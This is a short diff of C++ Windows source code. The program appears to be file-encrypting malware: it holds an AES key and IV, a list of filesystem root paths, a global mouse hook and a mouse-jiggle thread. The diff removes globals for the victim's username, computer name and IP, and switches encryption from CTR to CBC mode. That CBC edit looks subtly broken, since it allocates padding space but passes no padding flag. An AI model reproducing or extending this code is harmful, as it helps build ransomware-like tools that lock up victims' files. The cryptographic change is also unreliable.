@@ -49,7 +49,6 @@ static HHOOK g_mouseHook = nullptr;
 static BYTE g_key[32];
 static BYTE g_iv[16];
 static std::vector<fs::path> g_roots;
-static std::wstring g_username = L"Unknown", g_compname = L"Unknown", g_ip = L"Unknown";
 
 std::string WideToAnsi(const std::wstring& wstr) {
     if (wstr.empty()) return std::string();
@@ -76,7 +75,7 @@ struct AesCtx {
 bool AesInit(AesCtx& c, const BYTE key[32], const BYTE iv[16]) {
     if (!BCRYPT_SUCCESS(BCryptOpenAlgorithmProvider(&c.hAlg, BCRYPT_AES_ALGORITHM, nullptr, 0))) return false;
     if (!BCRYPT_SUCCESS(BCryptSetProperty(c.hAlg, BCRYPT_CHAINING_MODE,
-        (PUCHAR)BCRYPT_CHAIN_MODE_CTR, sizeof(BCRYPT_CHAIN_MODE_CTR), 0))) return false;
+        (PUCHAR)BCRYPT_CHAIN_MODE_CBC, sizeof(BCRYPT_CHAIN_MODE_CBC), 0))) return false;
     if (!BCRYPT_SUCCESS(BCryptGenerateSymmetricKey(c.hAlg, &c.hKey, nullptr, 0,
         (PUCHAR)key, 32, 0))) return false;
     memcpy(c.iv, iv, 16);
@@ -85,9 +84,10 @@ bool AesInit(AesCtx& c, const BYTE key[32], const BYTE iv[16]) {
 
 bool AesCrypt(AesCtx& c, std::vector<BYTE>& data) {
     ULONG done = 0;
-    std::vector<BYTE> out(data.size());
+    std::vector<BYTE> out(data.size() + 16);
     if (!BCRYPT_SUCCESS(BCryptEncrypt(c.hKey, data.data(), (ULONG)data.size(),
         nullptr, c.iv, 16, out.data(), (ULONG)out.size(), &done, 0))) return false;
+    out.resize(done);
     data = std::move(out);
     return true;
 }
@@ -238,8 +238,6 @@ LRESULT CALLBACK MouseProc(int nCode, WPARAM wParam, LPARAM lParam) {
     }
     return CallNextHookEx(nullptr, nCode, wParam, lParam);
 }
-// ================= ЧАСТЬ 2 =================
-
 void JiggleMouse() {
     std::thread([]{
         POINT p;
